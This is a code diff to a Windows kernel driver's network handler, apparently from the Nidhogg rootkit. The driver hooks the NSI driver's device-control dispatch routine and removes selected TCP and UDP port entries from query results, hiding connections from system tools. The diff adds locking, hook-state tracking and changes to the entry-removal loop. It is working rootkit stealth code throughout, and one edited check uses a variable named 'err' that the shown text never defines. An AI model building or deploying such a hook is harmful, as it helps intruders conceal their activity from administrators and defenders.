@@ -1,11 +1,22 @@
 #include "pch.h"
 #include "NetworkHandler.h"
 
+/*
+* Description:
+* NetworkHandler initializes hidden-port lists and the NSI hook state.
+*
+* Parameters:
+* There are no parameters.
+*
+* Returns:
+* There is no return value.
+*/
 _IRQL_requires_max_(APC_LEVEL)
 NetworkHandler::NetworkHandler() {
 	callbackActivated = false;
 	originalNsiDispatchAddress = NULL;
-	rundown = RundownProtection();
+	hookedDriverObject = nullptr;
+	hookLock.Init();
 
 	if (!InitializeList(&hiddenTcpPorts))
 		ExRaiseStatus(STATUS_INSUFFICIENT_RESOURCES);
@@ -19,13 +30,9 @@ NetworkHandler::NetworkHandler() {
 _IRQL_requires_same_
 _IRQL_requires_(PASSIVE_LEVEL)
 NetworkHandler::~NetworkHandler() {
-	if (callbackActivated) {
-		NTSTATUS status = InstallNsiHook(true);
-
-		if (!NT_SUCCESS(status))
-			NidhoggLogger.Error(DRIVER_PREFIX "Failed to remove NSI hook: (0x%08X).\n", status);
-		callbackActivated = false;
-	}
+	NTSTATUS status = StopHook();
+	if (!NT_SUCCESS(status))
+		NidhoggLogger.Error(DRIVER_PREFIX "Failed to remove NSI hook: (0x%08X).\n", status);
 	rundown.Complete();
 	ClearHiddenPortsList(PortType::All);
 	FreeVirtualMemory(hiddenTcpPorts.Items);
@@ -58,8 +65,13 @@ NTSTATUS NetworkHandler::InstallNsiHook(_In_ bool remove) {
 	PDRIVER_OBJECT driverObject = nullptr;
 	NTSTATUS status = STATUS_SUCCESS;
 
-	RtlInitUnicodeString(&driverName, NSI_DRIVER_NAME);
-	status = ObReferenceObjectByName(&driverName, 
+	if (remove) {
+		if (!hookedDriverObject) return STATUS_INVALID_DEVICE_STATE;
+		driverObject = hookedDriverObject;
+	}
+	else {
+		RtlInitUnicodeString(&driverName, NSI_DRIVER_NAME);
+		status = ObReferenceObjectByName(&driverName,
 		OBJ_CASE_INSENSITIVE, 
 		NULL, 
 		0, 
@@ -67,26 +79,38 @@ NTSTATUS NetworkHandler::InstallNsiHook(_In_ bool remove) {
 		KernelMode, 
 		NULL, 
 		reinterpret_cast<PVOID*>(&driverObject));
-
-	if (!NT_SUCCESS(status))
-		return status;
+		if (!NT_SUCCESS(status)) return status;
+	}
 	LONG64* deviceControlAddress = reinterpret_cast<LONG64*>(&driverObject->MajorFunction[IRP_MJ_DEVICE_CONTROL]);
 
 	if (!remove) {
 		rundown.Reinit();
 		originalNsiDispatchAddress = reinterpret_cast<PVOID>(InterlockedExchange64(deviceControlAddress,
 			reinterpret_cast<LONG64>(HookedNsiDispatch)));
+		hookedDriverObject = driverObject;
 		callbackActivated = true;
 	}
 	else {
 		InterlockedExchange64(deviceControlAddress, reinterpret_cast<LONG64>(originalNsiDispatchAddress));
-		originalNsiDispatchAddress = nullptr;
 		callbackActivated = false;
 		rundown.Complete();
+		originalNsiDispatchAddress = nullptr;
+		hookedDriverObject = nullptr;
+		ObDereferenceObject(driverObject);
 	}
 
-	ObDereferenceObject(driverObject);
 	return status;
+}
+
+/*
+* Description: Remove the NSI hook while holding the hook state lock.
+* Parameters: There are no parameters.
+* Returns: NTSTATUS from hook removal, or STATUS_SUCCESS if inactive.
+*/
+_IRQL_requires_max_(APC_LEVEL)
+NTSTATUS NetworkHandler::StopHook() {
+	AutoLock lock(hookLock);
+	return callbackActivated ? InstallNsiHook(true) : STATUS_SUCCESS;
 }
 
 /*
@@ -130,6 +154,9 @@ bool NetworkHandler::FindHiddenPort(_In_ HiddenPort& port) const {
 */
 _IRQL_requires_max_(APC_LEVEL)
 bool NetworkHandler::AddHiddenPort(_In_ HiddenPort& port) {
+	if (!port.Port || (port.Type != PortType::TCP && port.Type != PortType::UDP))
+		return false;
+	AutoLock hookGuard(hookLock);
 	if (FindHiddenPort(port))
 		return false;
 	HiddenPort* newEntry = AllocateMemory<HiddenPort*>(sizeof(HiddenPort));
@@ -174,6 +201,7 @@ bool NetworkHandler::AddHiddenPort(_In_ HiddenPort& port) {
 */
 _IRQL_requires_max_(APC_LEVEL)
 bool NetworkHandler::RemoveHiddenPort(_In_ HiddenPort& port) {
+	AutoLock hookGuard(hookLock);
 	bool removed = false;
 
 	auto finder = [](_In_ const HiddenPort* entry, _In_ HiddenPort& other) -> bool {
@@ -226,6 +254,7 @@ bool NetworkHandler::RemoveHiddenPort(_In_ HiddenPort& port) {
 */
 _IRQL_requires_max_(APC_LEVEL)
 void NetworkHandler::ClearHiddenPortsList(_In_ PortType portType) {
+	AutoLock hookGuard(hookLock);
 	switch (portType) {
 	case PortType::TCP:
 		ClearList<HiddenPorts, HiddenPort>(&hiddenTcpPorts);
@@ -258,7 +287,6 @@ void NetworkHandler::ClearHiddenPortsList(_In_ PortType portType) {
 
 			if (!NT_SUCCESS(status))
 				NidhoggLogger.Error(DRIVER_PREFIX "Failed to remove NSI hook: (0x%08X).\n", status);
-			callbackActivated = false;
 		}
 		break;
 	}
@@ -275,51 +303,54 @@ void NetworkHandler::ClearHiddenPortsList(_In_ PortType portType) {
 * There is no return value.
 */
 _IRQL_requires_max_(APC_LEVEL)
-bool NetworkHandler::ListHiddenPorts(_Inout_ IoctlHiddenPorts* hiddenPorts) const {
+bool NetworkHandler::ListHiddenPorts(_Inout_ IoctlHiddenPorts* hiddenPorts, _In_ KPROCESSOR_MODE outputMode) const {
 	PLIST_ENTRY currentEntry = nullptr;
 	SIZE_T count = 0;
-	HiddenPorts hiddenPortsList;
+	const HiddenPorts* hiddenPortsList = nullptr;
 
 	if (!hiddenPorts)
 		return false;
 
 	switch (hiddenPorts->Type) {
 		case PortType::TCP:
-			hiddenPortsList = hiddenTcpPorts;
+			hiddenPortsList = &hiddenTcpPorts;
 			break;
 		case PortType::UDP:
-			hiddenPortsList = hiddenUdpPorts;
+			hiddenPortsList = &hiddenUdpPorts;
 			break;
 		default:
 			return false;
 	}
-	AutoLock locker(hiddenPortsList.Lock);
+	AutoLock locker(const_cast<PushLock&>(hiddenPortsList->Lock));
 
-	if (hiddenPortsList.Count == 0) {
+	if (hiddenPortsList->Count == 0) {
 		hiddenPorts->Count = 0;
 		return true;
 	}
-	if (hiddenPorts->Count != hiddenPortsList.Count) {
-		hiddenPorts->Count = hiddenPortsList.Count;
+	if (hiddenPorts->Count != hiddenPortsList->Count) {
+		hiddenPorts->Count = hiddenPortsList->Count;
 		return true;
 	}
-	MemoryGuard guard(hiddenPorts->Ports, static_cast<ULONG>(sizeof(IoctlHiddenPortEntry) * hiddenPortsList.Count), UserMode);
+	MemoryGuard guard(hiddenPorts->Ports, static_cast<ULONG>(sizeof(IoctlHiddenPortEntry) * hiddenPortsList->Count), outputMode);
 
 	if (!guard.IsValid())
 		return false;
 
-	currentEntry = hiddenPortsList.Items;
+	currentEntry = hiddenPortsList->Items;
 
-	while (currentEntry->Flink != hiddenPortsList.Items && count < hiddenPortsList.Count) {
+	while (currentEntry->Flink != hiddenPortsList->Items && count < hiddenPortsList->Count) {
 		currentEntry = currentEntry->Flink;
 		HiddenPort* item = CONTAINING_RECORD(currentEntry, HiddenPort, Entry);
 
 		if (item) {
-			hiddenPorts->Ports[count].Port = item->Port;
-			hiddenPorts->Ports[count].Remote = item->Remote;
+			IoctlHiddenPortEntry output{};
+			output.Port = item->Port;
+			output.Remote = item->Remote;
+			if (!NT_SUCCESS(WriteProcessMemory(&output, PsGetCurrentProcess(),
+				&hiddenPorts->Ports[count], sizeof(output), KernelMode, false, false)))
+				return false;
 		}
 		count++;
-		currentEntry = currentEntry->Flink;
 	}
 	return true;
 }
@@ -381,8 +412,8 @@ NTSTATUS HidePort(_Inout_ PVOID entries,
 				&statusEntries[index + 1],
 				bytesToMoveStatus);
 
-			if (!NT_SUCCESS(status))
-				return status;
+			if (err != 0)
+				return STATUS_UNSUCCESSFUL;
 		}
 
 		if (processEntries) {
@@ -392,8 +423,8 @@ NTSTATUS HidePort(_Inout_ PVOID entries,
 				&processEntries[index + 1],
 				bytesToMoveProcess);
 
-			if (!NT_SUCCESS(status))
-				return status;
+			if (err != 0)
+				return STATUS_UNSUCCESSFUL;
 		}
 	}
 	nsiParameter->Count--;
@@ -415,7 +446,6 @@ NTSTATUS HidePort(_Inout_ PVOID entries,
 _IRQL_requires_max_(APC_LEVEL)
 _IRQL_requires_same_
 NTSTATUS NsiIrpComplete(_Inout_ PDEVICE_OBJECT deviceObject, _Inout_ PIRP irp, _Inout_ PVOID irpContext) {
-	SIZE_T entriesHidden = 0;
 	MODE addressMode = UserMode;
 	MemoryGuard guard = MemoryGuard();
 	HookedCompletionRoutine* context = static_cast<HookedCompletionRoutine*>(irpContext);
@@ -466,7 +496,8 @@ NTSTATUS NsiIrpComplete(_Inout_ PDEVICE_OBJECT deviceObject, _Inout_ PIRP irp, _
 									i))) {
 									break;
 								}
-								entriesHidden++;
+								--i;
+								continue;
 							}
 
 							hiddenPort.Port = htohs(tcpEntries[i].Remote.Port);
@@ -483,7 +514,8 @@ NTSTATUS NsiIrpComplete(_Inout_ PDEVICE_OBJECT deviceObject, _Inout_ PIRP irp, _
 									i))) {
 									break;
 								}
-								entriesHidden++;
+								--i;
+								continue;
 							}
 						}
 						__except (EXCEPTION_EXECUTE_HANDLER) {}
@@ -517,7 +549,8 @@ NTSTATUS NsiIrpComplete(_Inout_ PDEVICE_OBJECT deviceObject, _Inout_ PIRP irp, _
 									i))) {
 									break;
 								}
-								entriesHidden++;
+								--i;
+								continue;
 							}
 						}
 						__except (EXCEPTION_EXECUTE_HANDLER) { }
@@ -525,7 +558,6 @@ NTSTATUS NsiIrpComplete(_Inout_ PDEVICE_OBJECT deviceObject, _Inout_ PIRP irp, _
 					guard.UnguardMemory();
 				}
 
-				nsiParameter->Count -= entriesHidden;
 			}
 		} while (false);
 	}
